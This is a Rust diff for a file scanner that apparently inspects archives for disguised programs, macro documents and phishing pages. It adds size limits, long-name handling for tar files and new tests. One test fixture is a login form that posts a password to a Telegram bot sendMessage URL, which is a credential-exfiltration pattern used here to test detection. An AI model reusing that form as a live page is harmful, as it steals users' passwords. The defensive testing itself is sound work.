@@ -2,7 +2,7 @@
 //! Everything is read in memory, with caps against bombs.
 
 use std::io::{Cursor, Read};
-use std::sync::{Mutex, PoisonError};
+use std::sync::{Mutex, MutexGuard, PoisonError};
 use std::time::Instant;
 
 use flate2::read::GzDecoder;
@@ -10,7 +10,7 @@ use sevenz_rust2::{ArchiveReader, EntryDecision, Password};
 
 use super::file::{self, Entries, FileKind};
 use super::inside::{self, ARCHIVE_BUDGET, Inside, OLE};
-use super::{packed, pictures, rar};
+use super::{Signal, maker, packed, pictures, rar, scan};
 
 /// Unpacked and kept at the same time, for one file.
 const MAX_HELD_BYTES: u64 = 150 * 1024 * 1024;
@@ -20,6 +20,11 @@ const MAX_FILES: usize = 2_000;
 const MAX_APPS: usize = 3;
 const MAX_PROGRAMS: usize = 3;
 const HEAD_BYTES: u64 = 512;
+/// Real names are far shorter, and one can be as long as the archive.
+const MAX_NAME_BYTES: usize = 1024;
+const MAX_TAR_HEADER_BYTES: u64 = 64 * 1024;
+/// Reading a page takes several times its size.
+const MAX_PAGE_BYTES: usize = 2 * 1024 * 1024;
 const ZIP: &[u8] = b"PK\x03\x04";
 /// Pieces of compiled code that nobody can open, in many code projects.
 const CODE_PIECES: [&str; 4] = [".class", ".so", ".o", ".a"];
@@ -31,12 +36,15 @@ pub(super) struct Found {
     /// Programs named as something else, or as nothing known.
     pub programs: Vec<(String, FileKind)>,
     pub apps: Vec<Inside>,
+    /// What documents and web pages do when opened.
+    pub signals: Vec<Signal>,
 }
 
 /// The program to look up, as it is in the archive.
 pub(super) struct Program {
     pub name: String,
-    pub bytes: Vec<u8>,
+    pub fingerprint: String,
+    pub makers: Vec<String>,
     disguised: bool,
 }
 
@@ -55,6 +63,7 @@ struct Walk {
     left: u64,
     /// Inside a 7z that is itself packed.
     in_7z: bool,
+    is_zip: bool,
     files: usize,
     programs: usize,
     program: Option<Program>,
@@ -88,6 +97,7 @@ fn walk(bytes: &[u8], goal: Goal) -> Walk {
         started,
         left: most,
         in_7z: false,
+        is_zip: bytes.starts_with(ZIP),
         files: 0,
         programs: 0,
         program: None,
@@ -165,21 +175,30 @@ impl Walk {
     }
 
     fn sevenz(&mut self, bytes: &[u8], depth: u8) -> Option<()> {
-        // The memory for one that isn't the file itself, used by one at a time.
-        static WITHIN: Mutex<()> = Mutex::new(());
         if depth == 0 {
             return self.sevenz_files(bytes, depth);
         }
         if self.in_7z {
             return None;
         }
-        let asked = Instant::now();
-        let _turn = WITHIN.lock().unwrap_or_else(PoisonError::into_inner);
-        self.started += asked.elapsed();
+        let _turn = self.turn();
         self.in_7z = true;
         let read = self.sevenz_files(bytes, depth);
         self.in_7z = false;
         read
+    }
+
+    /// Held for the memory beside the files themselves, used by one at a time.
+    fn turn(&mut self) -> Option<MutexGuard<'static, ()>> {
+        static TURN: Mutex<()> = Mutex::new(());
+        // Its own 7z holds it already.
+        if self.in_7z {
+            return None;
+        }
+        let asked = Instant::now();
+        let turn = TURN.lock().unwrap_or_else(PoisonError::into_inner);
+        self.started += asked.elapsed();
+        Some(turn)
     }
 
     fn sevenz_files(&mut self, bytes: &[u8], depth: u8) -> Option<()> {
@@ -198,13 +217,15 @@ impl Walk {
         let total = sizes.fold(0, u64::saturating_add);
         if (0..files.len()).any(|index| reader.archive().is_file_encrypted(index)) {
             let names: Vec<_> = files.iter().map(|file| file.name.clone()).collect();
-            names.iter().for_each(|name| self.named(name, depth));
+            let names = names.iter().take(MAX_FILES);
+            names.for_each(|name| self.named(name, depth));
             self.found.entries.encrypted = true;
             return Some(());
         }
         if total > packed::MAX_7Z_UNPACKED_BYTES {
             let names: Vec<_> = files.iter().map(|file| file.name.clone()).collect();
-            names.iter().for_each(|name| self.named(name, depth));
+            let names = names.iter().take(MAX_FILES);
+            names.for_each(|name| self.named(name, depth));
             return None;
         }
         let read = reader.for_each_entries_with_decision(|entry, file| {
@@ -237,14 +258,36 @@ impl Walk {
 
     fn tar(&mut self, reader: impl Read, depth: u8) -> Option<()> {
         let mut archive = tar::Archive::new(reader);
-        for file in archive.entries().ok()? {
+        // Raw, or the library would keep a name as long as the whole archive.
+        let mut long_name = None;
+        for file in archive.entries().ok()?.raw(true) {
             if !self.may_go_on() {
                 break;
             }
             let mut file = file.ok()?;
-            if !file.header().entry_type().is_dir() {
-                let name = String::from_utf8_lossy(&file.path_bytes()).into_owned();
-                self.file(&name, &mut file, depth);
+            let kind = file.header().entry_type();
+            if kind.is_gnu_longname() || kind.is_pax_local_extensions() {
+                let mut header = Vec::new();
+                let most = MAX_TAR_HEADER_BYTES;
+                file.by_ref().take(most).read_to_end(&mut header).ok()?;
+                self.found.entries.cut |= header.len() as u64 == most;
+                long_name = match kind.is_gnu_longname() {
+                    true => Some(header.split(|&byte| byte == 0).next()?.to_vec()),
+                    false => tar::PaxExtensions::new(&header)
+                        .flatten()
+                        .find(|header| header.key_bytes() == b"path")
+                        .map(|header| header.value_bytes().to_vec())
+                        .or(long_name),
+                };
+                continue;
+            }
+            if kind.is_gnu_longlink() || kind.is_pax_global_extensions() {
+                continue;
+            }
+            let name = long_name.take();
+            if kind.is_file() || kind.is_contiguous() || kind.is_gnu_sparse() {
+                let name = name.unwrap_or_else(|| file.header().path_bytes().into_owned());
+                self.file(&String::from_utf8_lossy(&name), &mut file, depth);
             }
         }
         Some(())
@@ -267,7 +310,7 @@ impl Walk {
 
     fn named(&mut self, name: &str, depth: u8) {
         if depth > 0 && self.goal == Goal::Everything {
-            self.found.entries.names.push(name.to_owned());
+            self.found.entries.names.push(short(name));
         }
     }
 
@@ -289,13 +332,19 @@ impl Walk {
             return;
         }
         let known = file::kind_from_bytes(&head);
+        // A zip's own pages are read elsewhere.
+        let is_page = self.goal == Goal::Everything
+            && (named == Some(FileKind::WebPage) || known == Some(FileKind::WebPage))
+            && (depth > 0 || !self.is_zip);
         let whole = match self.goal {
             Goal::Apps => head.starts_with(ZIP),
             Goal::Everything | Goal::Program => {
                 // The start doesn't tell an app or an installer from a document.
                 is_app
+                    || is_page
                     || head.starts_with(ZIP)
                     || head.starts_with(OLE)
+                    || head.starts_with(file::RTF)
                     || known == Some(FileKind::Archive)
                     || self.goal == Goal::Program
                         && (is_program || known.is_some_and(file::is_installable))
@@ -319,16 +368,33 @@ impl Walk {
         self.left -= held;
         match real {
             Some(FileKind::Archive) if self.goal == Goal::Apps => {}
-            Some(FileKind::Archive) if !is_program => match depth + 1 < MAX_DEPTH {
+            Some(FileKind::Archive) if !is_program || is_app => match depth + 1 < MAX_DEPTH {
                 true => self.open(&bytes, depth + 1),
                 false => self.found.entries.cut = true,
             },
             Some(FileKind::AndroidApp) if self.goal != Goal::Program => {
                 match self.found.apps.len() < MAX_APPS {
-                    true => self.found.apps.push(inside::single_app(&bytes)),
-                    false => self.found.entries.cut = true,
+                    true => {
+                        let _turn = self.turn();
+                        self.found.apps.push(inside::single_app(&bytes));
+                    }
+                    false => self.found.entries.cut |= !is_split(name),
                 }
             }
+            Some(FileKind::Document) if self.goal == Goal::Everything => {
+                let _turn = self.turn();
+                let document = inside::document(&bytes);
+                self.found.entries.encrypted |= document.locked;
+                self.found.signals.extend(document.signals);
+            }
+            _ if is_page => match bytes.len() <= MAX_PAGE_BYTES {
+                true => {
+                    let _turn = self.turn();
+                    let page = inside::web_page(&bytes);
+                    self.found.signals.extend(page.signals);
+                }
+                false => self.found.entries.cut = true,
+            },
             _ => self.found.entries.cut |= named == Some(FileKind::Archive) && real.is_none(),
         }
         self.left += held;
@@ -339,8 +405,9 @@ impl Walk {
             let disguised = !is_program || file::disguise_inside(name).is_some();
             if self.program.is_none() || disguised {
                 self.program = Some(Program {
-                    name: name.to_owned(),
-                    bytes,
+                    name: short(name),
+                    fingerprint: scan::fingerprint(&bytes),
+                    makers: maker::makers(&bytes),
                     disguised,
                 });
             }
@@ -350,9 +417,18 @@ impl Walk {
     fn tell(&mut self, name: &str, real: Option<FileKind>) {
         let named_so = file::kind_from_name(name).is_some_and(file::is_program);
         if let Some(real) = real.filter(|&real| !named_so && file::is_installable(real)) {
-            self.found.programs.push((name.to_owned(), real));
+            self.found.programs.push((short(name), real));
         }
     }
+}
+
+/// The end of a name, which tells its type.
+fn short(name: &str) -> String {
+    let mut from = name.len().saturating_sub(MAX_NAME_BYTES);
+    while !name.is_char_boundary(from) {
+        from += 1;
+    }
+    name[from..].to_owned()
 }
 
 /// The parts of an app bundle for one language or phone.
@@ -362,12 +438,11 @@ fn is_split(name: &str) -> bool {
 
 #[cfg(test)]
 mod tests {
-    use super::super::Signal;
     use super::super::file::tests::{gzipped, sevenz_with, tar_with};
     use super::super::file::{Content, FileInfo, Scans, Unread, inspect, packed_fingerprint};
     use super::super::inside::Power;
     use super::super::inside::tests::{manifest, zipped};
-    use super::super::{Check, Subject, scan};
+    use super::super::{Check, Subject};
     use super::*;
 
     const EXE: &[u8] = b"MZ\x90\0 program";
@@ -519,6 +594,74 @@ mod tests {
         let found = check("game.apk", &app);
         assert_eq!(found.signals, [Signal::DangerousFile(FileKind::AndroidApp)]);
         assert_eq!(info(&found).unread, None);
+    }
+
+    #[test]
+    fn pages_and_documents_in_archives_within_are_read() {
+        let page: &[u8] = br#"<html><form action="https://api.telegram.org/bot1:a/sendMessage">
+            <input type="password"></form></html>"#;
+        let direct = check("login.html", page).signals;
+        let macros = zipped(&[
+            ("[Content_Types].xml", b"<Types/>"),
+            ("word/vbaProject.bin", b"x"),
+        ]);
+        let files: &[(&str, &[u8])] = &[("login.html", page), ("letter.docx", &macros)];
+        for bytes in [
+            sevenz_with(files),
+            tar_with(files),
+            zipped(&[("b.zip", &zipped(files))]),
+        ] {
+            let found = check("a.zip", &bytes).signals;
+            assert!(found.contains(&Signal::MacroDocument), "{found:?}");
+            let caught = |signal: &Signal| signal.is_hard();
+            assert!(
+                direct.iter().any(caught) && found.iter().any(caught),
+                "{found:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn a_bundle_inside_a_zip_is_opened() {
+        let bundle = zipped(&[("config.en.apk", &game()), ("base.apk", &trojan())]);
+        let found = check("a.zip", &zipped(&[("game.xapk", &bundle)]));
+        assert!(found.signals.contains(&Signal::StealsCodes));
+        assert_eq!(info(&found).unread, None);
+    }
+
+    #[test]
+    fn long_names_in_a_tar_are_read_but_not_kept_whole() {
+        let mut tar = tar::Builder::new(Vec::new());
+        for name in [
+            format!("{}invoice.pdf", "a/".repeat(100)),
+            "b".repeat(3_000),
+        ] {
+            let mut header = tar::Header::new_gnu();
+            header.set_size(EXE.len() as u64);
+            tar.append_data(&mut header, name, EXE).unwrap();
+        }
+        let tar = tar.into_inner().unwrap();
+        let found = look(&zipped(&[("b.tar", &tar)]));
+        assert!(found.programs[0].0.ends_with("/invoice.pdf"));
+        let longest = found.entries.names.iter().map(String::len).max();
+        assert_eq!(longest, Some(MAX_NAME_BYTES));
+    }
+
+    #[test]
+    fn a_long_name_outlasts_the_header_after_it() {
+        let mut tar = tar::Builder::new(Vec::new());
+        let mut add = |kind, bytes: &[u8]| {
+            let mut header = tar::Header::new_gnu();
+            header.set_entry_type(kind);
+            header.set_size(bytes.len() as u64);
+            header.set_cksum();
+            tar.append(&header, bytes).unwrap();
+        };
+        add(tar::EntryType::GNULongName, b"photo.jpg\0");
+        add(tar::EntryType::GNULongLink, b"x\0");
+        add(tar::EntryType::Regular, EXE);
+        let found = look(&zipped(&[("b.tar", &tar.into_inner().unwrap())]));
+        assert_eq!(found.programs[0].0, "photo.jpg");
     }
 
     #[test]
